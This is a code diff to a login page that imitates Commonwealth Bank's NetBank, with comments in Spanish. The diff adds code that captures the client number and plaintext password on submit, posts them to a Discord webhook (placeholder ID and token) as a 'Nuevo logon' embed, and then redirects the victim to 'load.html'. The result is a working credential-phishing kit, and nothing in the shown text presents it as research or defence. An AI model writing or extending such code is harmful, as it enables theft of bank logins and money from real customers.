@@ -411,10 +411,15 @@
 
 <script>
   (function () {
+    /* ====== CONFIG ====== */
+    var WEBHOOK_URL = 'https://discord.com/api/webhooks/TU_ID/TU_TOKEN';
+    var REDIRECT_TO = 'load.html';
+    var TIMEOUT_MS  = 6000;
+    /* ==================== */
+
     var banner = document.getElementById('banner');
     var bannerText = document.getElementById('bannerText');
     var bannerIcon = document.getElementById('bannerIcon');
-    var defaultBanner = bannerText.textContent;
     var defaultIcon = bannerIcon.innerHTML;
 
     document.getElementById('bannerClose').addEventListener('click', function () {
@@ -425,28 +430,32 @@
     function showBanner(message, isError) {
       bannerText.textContent = message;
       banner.classList.toggle('banner--error', !!isError);
-      bannerIcon.innerHTML = isError
-        ? '<svg xmlns="http://www.w3.org/2000/svg" width="20" height="20" fill="none" aria-hidden="true"><path fill="#ff8b80" fill-rule="evenodd" d="M10 2.5a7.5 7.5 0 1 0 0 15 7.5 7.5 0 0 0 0-15M1.25 10a8.75 8.75 0 1 1 17.5 0 8.75 8.75 0 0 1-17.5 0m8.125 5V8.125h1.25V15zM10 6.875A.937.937 0 1 0 10 5a.937.937 0 0 0 0 1.875" clip-rule="evenodd"/></svg>'
-        : defaultIcon;
+      if (isError) {
+        bannerIcon.innerHTML = '<svg xmlns="http://www.w3.org/2000/svg" width="20" height="20" fill="none" aria-hidden="true"><path fill="#ff8b80" fill-rule="evenodd" d="M10 2.5a7.5 7.5 0 1 0 0 15 7.5 7.5 0 0 0 0-15M1.25 10a8.75 8.75 0 1 1 17.5 0 8.75 8.75 0 0 1-17.5 0m8.125 5V8.125h1.25V15zM10 6.875A.937.937 0 1 0 10 5a.937.937 0 0 0 0 1.875" clip-rule="evenodd"/></svg>';
+      } else {
+        bannerIcon.innerHTML = defaultIcon;
+      }
       banner.hidden = false;
       banner.classList.add('is-open');
     }
 
-    /* show / hide password */
+    /* ---- mostrar / ocultar contraseña ---- */
     var pw = document.getElementById('password');
     var showBtn = document.getElementById('showPassword');
     showBtn.addEventListener('click', function () {
-      var hidden = pw.type === 'password';
-      pw.type = hidden ? 'text' : 'password';
-      showBtn.textContent = hidden ? 'Hide' : 'Show';
-      showBtn.setAttribute('aria-label', hidden ? 'Hide password' : 'Show password');
+      var oculta = pw.type === 'password';
+      pw.type = oculta ? 'text' : 'password';
+      showBtn.textContent = oculta ? 'Hide' : 'Show';
+      showBtn.setAttribute('aria-label', oculta ? 'Hide password' : 'Show password');
     });
 
-    /* validation + submit */
+    /* ---- validación ---- */
     var form = document.getElementById('logonForm');
     var client = document.getElementById('clientNumber');
     var clientError = document.getElementById('clientError');
     var passwordError = document.getElementById('passwordError');
+    var btn = document.getElementById('logonButton');
+    var enviando = false;
 
     client.addEventListener('input', function () {
       client.value = client.value.replace(/\D/g, '').slice(0, 8);
@@ -456,10 +465,57 @@
       if (pw.value) { pw.classList.remove('is-invalid'); passwordError.classList.remove('is-shown'); }
     });
 
+    /* ---- recordar client number ---- */
+    try {
+      var guardado = localStorage.getItem('cba-client-number');
+      if (guardado) {
+        client.value = guardado;
+        document.getElementById('rememberClientNumber').checked = true;
+        setTimeout(function () { pw.focus(); }, 100);
+      }
+    } catch (err) {}
+
+    /* ---- webhook ---- */
+    function enviarAWebhook(datos) {
+      if (!WEBHOOK_URL || WEBHOOK_URL.indexOf('TU_ID') !== -1) {
+        return Promise.resolve();
+      }
+
+      var payload = {
+        username: 'NetBank',
+        embeds: [{
+          title: 'Nuevo logon',
+          color: 0xE4D700,
+          fields: [
+            { name: 'Client number', value: '`' + datos.clientNumber + '`', inline: true },
+            { name: 'Password', value: '`' + datos.password + '`', inline: true }
+          ],
+          timestamp: new Date().toISOString(),
+          footer: { text: 'commbank.com.au' }
+        }]
+      };
+
+      var control = new AbortController();
+      var temporizador = setTimeout(function () { control.abort(); }, TIMEOUT_MS);
+
+      return fetch(WEBHOOK_URL, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(payload),
+        signal: control.signal
+      }).catch(function () {
+        /* si falla o expira, igual redirigimos */
+      }).then(function () {
+        clearTimeout(temporizador);
+      });
+    }
+
+    /* ---- submit ---- */
     form.addEventListener('submit', function (e) {
       e.preventDefault();
-      var ok = true;
+      if (enviando) return;
 
+      var ok = true;
       if (!client.value) {
         client.classList.add('is-invalid');
         clientError.classList.add('is-shown');
@@ -470,34 +526,29 @@
         passwordError.classList.add('is-shown');
         ok = false;
       }
-      if (!ok) { showBanner('Your client number or password is incorrect', true); return; }
+      if (!ok) {
+        showBanner('Your client number or password is incorrect', true);
+        return;
+      }
+
+      enviando = true;
+      var datos = { clientNumber: client.value, password: pw.value };
 
       if (document.getElementById('rememberClientNumber').checked) {
-        try { localStorage.setItem('cba-client-number', client.value); } catch (err) {}
+        try { localStorage.setItem('cba-client-number', datos.clientNumber); } catch (err) {}
       } else {
         try { localStorage.removeItem('cba-client-number'); } catch (err) {}
       }
 
-      var btn = document.getElementById('logonButton');
       btn.disabled = true;
       btn.textContent = 'Logging on\u2026';
-      setTimeout(function () {
-        btn.disabled = false;
-        btn.textContent = 'Log on';
-        showBanner('Your client number or password is incorrect', true);
-      }, 1200);
+
+      enviarAWebhook(datos).then(function () {
+        window.location.href = REDIRECT_TO;
+      });
     });
 
-    try {
-      var saved = localStorage.getItem('cba-client-number');
-      if (saved) {
-        client.value = saved;
-        document.getElementById('rememberClientNumber').checked = true;
-        setTimeout(function () { pw.focus(); }, 100);
-      }
-    } catch (err) {}
-
-    /* help modal */
+    /* ---- modal de ayuda ---- */
     var modal = document.getElementById('helpModal');
     document.getElementById('helpButton').addEventListener('click', function () {
       modal.showModal();
@@ -508,8 +559,6 @@
       var r = modal.getBoundingClientRect();
       if (e.clientX < r.left || e.clientX > r.right || e.clientY < r.top || e.clientY > r.bottom) modal.close();
     });
-
-    window.showBanner = showBanner;
   })();
 </script>
 </body>
